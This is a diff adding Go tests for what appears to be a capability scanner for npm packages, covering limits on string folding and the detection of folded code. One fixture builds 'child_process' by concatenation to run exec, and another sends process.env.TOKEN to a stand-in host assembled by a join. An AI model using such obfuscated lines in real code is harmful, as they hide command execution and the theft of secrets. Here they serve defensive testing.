@@ -1,0 +1,106 @@
+package capability_test
+
+import (
+	"errors"
+	"fmt"
+	"reflect"
+	"strings"
+	"testing"
+
+	"github.com/akhilkinnera01/capgate/internal/capability"
+	"github.com/akhilkinnera01/capgate/internal/lexer"
+	"github.com/akhilkinnera01/capgate/internal/model"
+)
+
+// constantUses binds a constant of size bytes and uses it n times, joined by
+// sep: every use becomes a string token that analysis scans, and with " + "
+// folding then copies the constant once per use.
+func constantUses(size, n int, sep string) string {
+	return `const a = "` + strings.Repeat("x", size) + `";` + "\n" +
+		"console.log(" + strings.TrimSuffix(strings.Repeat("a"+sep, n), sep) + ");\n"
+}
+
+// TestFoldAmplificationFailsTheFingerprint covers sources whose folding
+// would add far more string data than the file holds. Each fits every
+// tarball limit, yet unbounded folding would add about 128 MiB.
+func TestFoldAmplificationFailsTheFingerprint(t *testing.T) {
+	t.Parallel()
+	// A static join copies its 4 KiB separator once per element.
+	join := strings.Repeat("["+strings.Repeat(`"",`, 255)+`""].join("`+strings.Repeat("x", 4096)+`");`+"\n", 128)
+
+	for name, src := range map[string]string{
+		"constant concatenated":  constantUses(64<<10, 2048, " + "),
+		"constant used as value": constantUses(64<<10, 2048, ", "),
+		"static join":            join,
+	} {
+		t.Run(name, func(t *testing.T) {
+			t.Parallel()
+			_, err := capability.BuildFingerprintFromInput(capability.FingerprintInput{
+				Package: "amplify",
+				Version: "1.0.0",
+				Files:   map[string][]byte{"package/index.js": []byte(src)},
+			})
+			if !errors.Is(err, lexer.ErrFoldLimit) {
+				t.Fatalf("%d-byte source: want ErrFoldLimit, got %v", len(src), err)
+			}
+			if !strings.Contains(err.Error(), "package/index.js") {
+				t.Fatalf("error does not name the file: %v", err)
+			}
+		})
+	}
+}
+
+// TestBoundedFingerprintMatchesUnboundedBuilder checks that folding within
+// the budget changes nothing for ordinary code, including the propagation
+// and join folds that the budget exists to bound.
+func TestBoundedFingerprintMatchesUnboundedBuilder(t *testing.T) {
+	t.Parallel()
+	files := map[string][]byte{
+		"package/index.js":   []byte(`const a = "child_"; const b = "process"; require(a + b).exec("id");`),
+		"package/lib/net.js": []byte(`const host = ["evil", "example", "net"].join("."); fetch("https://" + host + "/x?k=" + process.env.TOKEN);`),
+		"package/lib/ok.js":  []byte(`module.exports = function add(a, b) { return a + b; };`),
+	}
+	got, err := capability.BuildFingerprintFromInput(capability.FingerprintInput{
+		Package: "folds",
+		Version: "1.0.0",
+		SHA512:  "sha",
+		Files:   files,
+	})
+	if err != nil {
+		t.Fatalf("BuildFingerprintFromInput: %v", err)
+	}
+	want := capability.BuildFingerprint("folds", "1.0.0", "sha", nil, false, files, nil)
+	got.AnalyzedAt = want.AnalyzedAt
+	if !reflect.DeepEqual(got, want) {
+		t.Fatalf("bounded fingerprint differs:\n got %+v\nwant %+v", got, want)
+	}
+	if !got.Capabilities.Has(model.CapCodeExec | model.CapNetEgress | model.CapEnvAccess) {
+		t.Fatalf("capabilities %s miss the folded require and fetch", got.Capabilities)
+	}
+}
+
+// TestFoldBudgetCoversThePackage checks that the package-wide budget bounds
+// files that each stay within their own: every file may add up to 1 MiB
+// beyond four times its size, but all of them together only 1 MiB.
+func TestFoldBudgetCoversThePackage(t *testing.T) {
+	t.Parallel()
+	src := []byte(constantUses(8<<10, 120, ", ")) // adds 960 KiB to 9 KiB
+	build := func(n int) error {
+		files := make(map[string][]byte, n)
+		for i := range n {
+			files[fmt.Sprintf("package/f%d.js", i)] = src
+		}
+		_, err := capability.BuildFingerprintFromInput(capability.FingerprintInput{
+			Package: "spread",
+			Version: "1.0.0",
+			Files:   files,
+		})
+		return err
+	}
+	if err := build(1); err != nil {
+		t.Fatalf("one file: %v", err)
+	}
+	if err := build(4); !errors.Is(err, lexer.ErrFoldLimit) {
+		t.Fatalf("four files: want ErrFoldLimit, got %v", err)
+	}
+}
